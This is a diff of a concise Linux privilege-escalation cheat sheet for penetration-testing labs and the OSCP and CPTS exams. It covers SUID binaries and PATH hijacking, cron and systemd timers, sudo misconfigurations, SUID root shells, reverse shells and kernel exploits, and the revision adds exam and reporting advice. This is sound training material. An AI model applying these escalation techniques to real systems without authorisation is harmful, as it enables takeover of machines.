-- **Stabilise before `sudo`/`su`** — they need a TTY. "Authentication failure" with the right password usually means a raw shell, not a wrong password.
-- **SUID + GTFOBins** covers a huge share of labs — and **ignore the default SUID/caps set** so you don't burn time on `passwd`/`ping`.
-- **On a custom SUID binary, run `strings` before anything else.** The way it calls its helper (bare name vs. local writable file vs. absolute path) picks your exploit for you — PATH hijack, overwrite-the-callee, or move on.
-- **`-p`, always** — `bash`/`sh` drop privileges on an EUID/UID mismatch without it. `uid=0(root)` is the win even if `gid=` and the prompt still say your user.
-- **Empty crontab ≠ no job** — always run `systemctl list-timers --all` **and** pspy. Systemd timers are the vector the old checklists miss.
-- **Re-executing timer/cron beats a long-running daemon** — a daemon holds old code in memory and won't re-read your edit; restarting it is usually blocked by polkit.
+- **Read the run-as part of `sudo -l`** — `(user2 : user2)` is lateral movement (`sudo -u user2`), not a dead end. And check `sudo -V`: a vulnerable sudo needs no sudo rights at all.
+- **Stabilise before `sudo`/`su`** — "Authentication failure" with the right password usually means no TTY.
+- **On a custom SUID binary, `strings` before anything else** — how it calls its helper picks your exploit.
+- **`-p`, always.** `uid=0(root)` is the win even if `gid=` and the prompt still show your user.
+- **Empty crontab ≠ no job** — run `systemctl list-timers --all` **and** pspy.
 - **Group-writable counts** — `root:<yourgroup>` on a root-run script is a full vector.
-- **Canary before you wait** — confirm root runs the exact copy you edited before wasting an interval.
-- **`/tmp/rootbash -p`, never without `-p`** — and if `/tmp` is `noexec`, use a reverse shell instead.
-- **Credential reuse** — test every found password against `su`, SSH, and `sudo -l`. App-admin ≠ OS root.
-- **linpeas: tee it, read by section, and its "-r" line is a notice not an error.** Red-on-yellow = check first.
-- **Kernel exploits last** — heuristic and can crash the box. Exhaust sudo/SUID/cron/timers/capabilities/NFS first.
-- **`2>/dev/null` on all `find`; `ls -la` not `ls`.**
+- **Canary before you wait** — confirm root runs the exact copy you edited.
+- **Credential reuse** — test every found password against `su`, SSH and `sudo -l`.
+- **OSCP: linpeas finds, you exploit.** Never rely on a tool's automatic exploitation; do each step by hand and screenshot it for the report.
+- **OSCP: Metasploit is one machine only** — `local_exploit_suggester` counts. Use LES / manual review instead.
+- **CPTS: explain, don't just exploit.** For each privesc, the report should say what was misconfigured, why it gave root, and how to fix it.
+- **Report-ready:** for every step, keep the exact command, its output, and a screenshot showing `id` / `hostname` / the flag. Both exams grade on reproducibility.
+- **Kernel exploits last** — and read the source first.
